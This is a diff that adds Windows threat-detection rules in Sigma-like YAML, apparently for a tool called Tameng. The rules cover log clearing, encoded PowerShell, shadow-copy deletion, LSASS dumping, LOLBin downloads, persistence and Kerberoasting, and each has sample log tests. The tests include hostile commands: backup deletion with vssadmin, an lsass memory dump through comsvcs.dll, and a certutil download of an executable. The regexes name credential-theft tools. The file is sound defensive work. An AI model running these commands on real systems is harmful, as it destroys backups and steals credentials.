@@ -1,0 +1,241 @@
+title: Security log was cleared
+id: windows-log-cleared
+status: stable
+description: Somebody deleted the Windows event log. There is hardly ever a good reason for it.
+references: [https://attack.mitre.org/techniques/T1070/001/]
+tags: [attack.defense_impairment, attack.t1685.005]
+falsepositives: [A machine that is being prepared as an image]
+level: high
+detection:
+  selection: {event.action: log-cleared}
+  condition: selection
+tameng:
+  confidence: 0.9
+  entity: [host.name]
+  response: [Rely on the copies in Tameng., Find out who did it and what happened in the hour before.]
+  tests:
+    - {name: 1102, fires: true, lines: ['{"winlog":{"event_id":1102,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"SubjectUserName":"alice"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: login, fires: false, lines: ['{"winlog":{"event_id":4624,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"TargetUserName":"alice"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Encoded PowerShell command
+id: windows-powershell-encoded
+description: PowerShell was started with a command that is hidden in Base64, or with options that hide the window and ignore the policy.
+tags: [attack.execution, attack.stealth, attack.t1059.001, attack.t1027.010]
+falsepositives: [Software distribution such as Intune and SCCM]
+level: medium
+logsource: {category: process_creation}
+detection:
+  image:
+    Image|endswith: ['\powershell.exe', '\pwsh.exe']
+  encoded:
+    CommandLine|re: '(?i)\s[-/](?:e|en|enc|enco|encod|encode|encoded|encodedc\w*)\s+[A-Za-z0-9+/=]{30,}'
+  hidden:
+    CommandLine|re: '(?i)-w(?:in|indowstyle)?\s+(?:h|hidden|1)\b'
+  download:
+    CommandLine|re: '(?i)downloadstring|downloadfile|invoke-webrequest|\biwr\b|net\.webclient|\biex\b|invoke-expression|frombase64string|bitstransfer'
+  condition: image and (encoded or (hidden and download))
+tameng:
+  confidence: 0.7
+  entity: [host.name]
+  response: [Decode the command and read it., Look at the parent process. An Office program or a browser is a bad sign., 'If nobody knows it, isolate the machine.']
+  tests:
+    - {name: encoded, fires: true, lines: ['{"winlog":{"event_id":1,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Image":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAGMAbABpAGUAbgB0ACkA","ParentImage":"C:\\Windows\\explorer.exe","User":"PC-1\\alice"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: usual script, fires: false, lines: ['{"winlog":{"event_id":1,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Image":"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe","CommandLine":"powershell.exe -File C:\\scripts\\inventory.ps1","User":"PC-1\\alice"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Office program starts a command interpreter
+id: windows-office-shell
+description: Word, Excel, Outlook or a PDF reader started a program that runs commands. That is how many attacks by mail begin.
+tags: [attack.execution, attack.initial_access, attack.t1204.002, attack.t1566.001, attack.t1059]
+falsepositives: [Old macros and add-ins of the company]
+level: high
+logsource: {category: process_creation}
+detection:
+  parent:
+    ParentImage|endswith: ['\winword.exe', '\excel.exe', '\powerpnt.exe', '\outlook.exe', '\onenote.exe', '\mspub.exe', '\acrord32.exe', '\acrobat.exe']
+  child:
+    Image|endswith: ['\cmd.exe', '\powershell.exe', '\pwsh.exe', '\wscript.exe', '\cscript.exe', '\mshta.exe', '\rundll32.exe', '\regsvr32.exe', '\certutil.exe', '\bitsadmin.exe', '\msiexec.exe', '\schtasks.exe']
+  condition: parent and child
+tameng:
+  confidence: 0.85
+  entity: [host.name]
+  response: [Isolate the machine., Find the document and everybody else who has received it.]
+  tests:
+    - {name: word starts cmd, fires: true, lines: ['{"winlog":{"event_id":1,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Image":"C:\\Windows\\System32\\cmd.exe","CommandLine":"cmd.exe /c whoami","ParentImage":"C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: explorer starts cmd, fires: false, lines: ['{"winlog":{"event_id":1,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Image":"C:\\Windows\\System32\\cmd.exe","CommandLine":"cmd.exe","ParentImage":"C:\\Windows\\explorer.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Backups are deleted
+id: windows-shadow-copies
+description: Shadow copies or the recovery environment are removed. Ransomware does this right before it starts to encrypt.
+tags: [attack.impact, attack.t1490]
+falsepositives: [Some backup products]
+level: critical
+logsource: {category: process_creation}
+detection:
+  selection:
+    CommandLine|re: '(?i)vssadmin(?:\.exe)?"?\s+(?:delete\s+shadows|resize\s+shadowstorage)|wmic(?:\.exe)?"?\s+shadowcopy\s+delete|bcdedit(?:\.exe)?"?\s+.*(?:recoveryenabled\s+no|bootstatuspolicy\s+ignoreallfailures)|wbadmin(?:\.exe)?"?\s+delete\s+(?:catalog|systemstatebackup|backup)|win32_shadowcopy.*(?:delete|remove-)'
+  condition: selection
+tameng:
+  confidence: 0.9
+  entity: [host.name]
+  response: [Isolate the machine at once., Look for the same command on other machines., Make sure that the backups cannot be reached from the network.]
+  tests:
+    - {name: vssadmin, fires: true, lines: ['{"winlog":{"event_id":4688,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"NewProcessName":"C:\\Windows\\System32\\vssadmin.exe","CommandLine":"vssadmin.exe Delete Shadows /All /Quiet"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: list, fires: false, lines: ['{"winlog":{"event_id":4688,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"NewProcessName":"C:\\Windows\\System32\\vssadmin.exe","CommandLine":"vssadmin.exe list shadows"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Passwords are read from memory
+id: windows-lsass
+description: A program opened the process that holds the logins, or a command writes its memory to a file.
+tags: [attack.credential_access, attack.t1003.001]
+falsepositives: [Security products, Task Manager when somebody makes a dump on purpose]
+level: high
+detection:
+  access:
+    event.action: process-access
+    TargetImage|endswith: '\lsass.exe'
+    GrantedAccess: ['0x1010', '0x1410', '0x1438', '0x143a', '0x1fffff', '0x1f1fff', '0x1f3fff']
+  known:
+    SourceImage|startswith: ['C:\Program Files\', 'C:\Program Files (x86)\', 'C:\ProgramData\Microsoft\Windows Defender\', 'C:\Windows\System32\svchost.exe', 'C:\Windows\System32\csrss.exe', 'C:\Windows\System32\wininit.exe']
+  command:
+    process.command_line|re: '(?i)comsvcs(?:\.dll)?[ ,#+]+(?:minidump|24)|procdump(?:64)?(?:\.exe)?"?\s+.*lsass|sekurlsa::|lsadump::|mimikatz|nanodump|(?:reg(?:\.exe)?"?\s+save\s+hklm\\(?:sam|security|system))'
+  condition: (access and not known) or command
+tameng:
+  confidence: 0.8
+  entity: [host.name]
+  response: [Isolate the machine., 'Change the passwords of everybody who was logged in there, administrators first.', Turn on Credential Guard and LSA protection.]
+  tests:
+    - {name: comsvcs, fires: true, lines: ['{"winlog":{"event_id":1,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Image":"C:\\Windows\\System32\\rundll32.exe","CommandLine":"rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump 624 C:\\temp\\l.dmp full"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: access, fires: true, lines: ['{"winlog":{"event_id":10,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"SourceImage":"C:\\Users\\alice\\x.exe","TargetImage":"C:\\Windows\\system32\\lsass.exe","GrantedAccess":"0x1010"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: virus scanner, fires: false, lines: ['{"winlog":{"event_id":10,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"SourceImage":"C:\\Program Files\\Scanner\\s.exe","TargetImage":"C:\\Windows\\system32\\lsass.exe","GrantedAccess":"0x1010"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Windows program used to download or run something
+id: windows-lolbin
+description: Programs that belong to Windows are used in ways that hide a download or run foreign code.
+references: [https://lolbas-project.github.io/]
+tags: [attack.stealth, attack.command_and_control, attack.t1218, attack.t1105]
+falsepositives: [Rare scripts of administrators]
+level: high
+logsource: {category: process_creation}
+detection:
+  selection:
+    CommandLine|re: '(?i)certutil(?:\.exe)?"?\s+.*(?:-|/)(?:urlcache|verifyctl|decode)\b.*(?:http|\.b64|\.txt)|bitsadmin(?:\.exe)?"?\s+.*/transfer|mshta(?:\.exe)?"?\s+.*(?:https?:|javascript:|vbscript:)|regsvr32(?:\.exe)?"?\s+.*/i:https?:|rundll32(?:\.exe)?"?\s+.*(?:javascript:|url\.dll,\s*(?:openurl|fileprotocolhandler)\s+https?)|msiexec(?:\.exe)?"?\s+.*(?:/i|/q\w*)\s+.*https?://|wmic(?:\.exe)?"?\s+.*(?:/format:.*https?|process\s+call\s+create)|installutil(?:\.exe)?"?\s+.*/logfile=\s*/logtoconsole=false'
+  condition: selection
+tameng:
+  confidence: 0.75
+  entity: [host.name]
+  response: [Find out what was downloaded or started., 'If nobody has done it on purpose, isolate the machine.']
+  tests:
+    - {name: certutil, fires: true, lines: ['{"winlog":{"event_id":4688,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"NewProcessName":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil.exe -urlcache -split -f http://203.0.113.9/a.exe C:\\temp\\a.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: certificate, fires: false, lines: ['{"winlog":{"event_id":4688,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"NewProcessName":"C:\\Windows\\System32\\certutil.exe","CommandLine":"certutil.exe -store My"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: New service from an unusual place
+id: windows-service-installed
+description: A service was installed whose program lies in a directory for users or temporary files, or is a command line.
+tags: [attack.execution, attack.persistence, attack.privilege_escalation, attack.lateral_movement, attack.t1543.003, attack.t1569.002, attack.t1021.002]
+falsepositives: [A few installers]
+level: high
+detection:
+  selection: {event.action: service-installed}
+  place:
+    process.executable|re: '(?i)\\(?:users|temp|windows\\temp|programdata|perflogs|public|appdata)\\|%comspec%|cmd(?:\.exe)?\s+/c|powershell|\\\\127\.0\.0\.1\\|\\admin\$\\|psexesvc|^%systemroot%\\[a-z]{8}\.exe$'
+  condition: selection and place
+tameng:
+  confidence: 0.8
+  entity: [host.name, service.name]
+  response: [Look at the program and who has installed the service., 'If nobody knows it, isolate the machine.', Look for the same service on other machines.]
+  tests:
+    - {name: psexec, fires: true, lines: ['{"winlog":{"event_id":7045,"channel":"System","computer_name":"pc-1","record_id":5,"event_data":{"ServiceName":"PSEXESVC","ImagePath":"%SystemRoot%\\PSEXESVC.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: driver, fires: false, lines: ['{"winlog":{"event_id":7045,"channel":"System","computer_name":"pc-1","record_id":5,"event_data":{"ServiceName":"Backup","ImagePath":"C:\\Program Files\\Backup\\agent.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Program is started at every login
+id: windows-run-key
+description: A value was written into one of the registry keys whose programs start automatically, and it points to an unusual place.
+tags: [attack.persistence, attack.t1547.001]
+falsepositives: [Programs that install themselves for one user]
+level: medium
+detection:
+  selection:
+    event.action: registry-changed
+    registry.path|re: '(?i)\\(?:currentversion\\(?:run|runonce|policies\\explorer\\run|winlogon\\(?:shell|userinit))|image file execution options\\[^\\]+\\debugger)'
+  place:
+    registry.data|re: '(?i)\\(?:temp|appdata\\(?:local\\temp|roaming)|public|programdata|perflogs)\\|powershell|mshta|wscript|cscript|rundll32|regsvr32|cmd(?:\.exe)?\s+/c'
+  condition: selection and place
+tameng:
+  confidence: 0.65
+  entity: [host.name, registry.path]
+  response: [Look at the program., 'If nobody knows it, remove the value and isolate the machine.']
+  tests:
+    - {name: temp, fires: true, lines: ['{"winlog":{"event_id":13,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"TargetObject":"HKU\\S-1-5-21\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Updater","Details":"C:\\Users\\alice\\AppData\\Local\\Temp\\u.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: usual program, fires: false, lines: ['{"winlog":{"event_id":13,"channel":"Microsoft-Windows-Sysmon/Operational","computer_name":"pc-1","record_id":5,"event_data":{"TargetObject":"HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\Audio","Details":"C:\\Program Files\\Audio\\a.exe"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Protection was switched off
+id: windows-defender-off
+description: The virus protection of Windows was switched off, or got an exception for a whole directory by command.
+tags: [attack.defense_impairment, attack.t1685]
+falsepositives: [Installation of another virus scanner]
+level: high
+detection:
+  event: {event.action: protection-disabled}
+  command:
+    process.command_line|re: '(?i)set-mppreference\s+.*-disable\w+\s+(?:\$true|1)|add-mppreference\s+.*-exclusion(?:path|process|extension)|(?:sc|net)(?:\.exe)?"?\s+(?:stop|config|delete)\s+(?:windefend|wscsvc|sense|mpssvc)|netsh(?:\.exe)?"?\s+advfirewall\s+set\s+\w+\s+state\s+off'
+  condition: 1 of them
+tameng:
+  confidence: 0.75
+  entity: [host.name]
+  response: [Switch the protection on again., Find out who did it and what was started afterwards.]
+  tests:
+    - {name: event, fires: true, lines: ['{"winlog":{"event_id":5001,"channel":"Microsoft-Windows-Windows Defender/Operational","computer_name":"pc-1","record_id":5,"event_data":{}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: query, fires: false, lines: ['{"winlog":{"event_id":4688,"channel":"Security","computer_name":"pc-1","record_id":5,"event_data":{"NewProcessName":"C:\\Windows\\System32\\sc.exe","CommandLine":"sc.exe query windefend"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Malware found by the virus scanner
+id: windows-malware-found
+description: The virus protection of Windows found something.
+tags: [attack.execution, attack.t1204.002]
+level: medium
+detection:
+  selection: {event.action: malware-found}
+  condition: selection
+tameng:
+  confidence: 0.85
+  entity: [host.name, rule.name]
+  response: [See whether it was removed (1117) or only found (1116)., Find out how it got there.]
+  tests:
+    - {name: found, fires: true, lines: ['{"winlog":{"event_id":1116,"channel":"Microsoft-Windows-Windows Defender/Operational","computer_name":"pc-1","record_id":5,"event_data":{"Threat Name":"Virus:DOS/EICAR_Test_File","Path":"file:_C:\\temp\\e.com"}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+    - {name: scan, fires: false, lines: ['{"winlog":{"event_id":1001,"channel":"Microsoft-Windows-Windows Defender/Operational","computer_name":"pc-1","record_id":5,"event_data":{}},"@timestamp":"2026-12-01T08:00:00Z"}']}
+---
+title: Ticket for a service with weak encryption
+id: base-kerberos-rc4
+name: kerberos_rc4
+level: informational
+detection:
+  selection:
+    event.action: service-ticket
+    TicketEncryptionType: ['0x17', '0x18']
+  machine:
+    ServiceName|endswith: '$'
+  condition: selection and not machine
+---
+title: Kerberoasting
+id: windows-kerberoasting
+description: One user asked for tickets of many services with an old kind of encryption, whose passwords can be guessed offline.
+references: [https://attack.mitre.org/techniques/T1558/003/]
+tags: [attack.credential_access, attack.t1558.003]
+falsepositives: [Old systems that know nothing but RC4]
+level: high
+correlation:
+  type: value_count
+  rules: kerberos_rc4
+  group-by: [user.name]
+  timespan: 10m
+  condition: {field: ServiceName, gte: 5}
+tameng:
+  confidence: 0.8
+  response: [Give service accounts long random passwords or use managed service accounts., Switch off RC4., Look at the machine that has asked.]
+  tests:
+    - name: eight services
+      fires: true
+      repeat: 8
+      lines: ['{"winlog":{"event_id":4769,"channel":"Security","computer_name":"dc-1","record_id":{n},"event_data":{"TargetUserName":"alice@EXAMPLE","ServiceName":"svc{n}","TicketEncryptionType":"0x17","Status":"0x0","IpAddress":"10.0.0.7"}},"@timestamp":"2026-12-01T08:00:00Z"}']
+    - name: modern encryption
+      fires: false
+      repeat: 8
+      lines: ['{"winlog":{"event_id":4769,"channel":"Security","computer_name":"dc-1","record_id":{n},"event_data":{"TargetUserName":"alice@EXAMPLE","ServiceName":"svc{n}","TicketEncryptionType":"0x12","Status":"0x0","IpAddress":"10.0.0.7"}},"@timestamp":"2026-12-01T08:00:00Z"}']
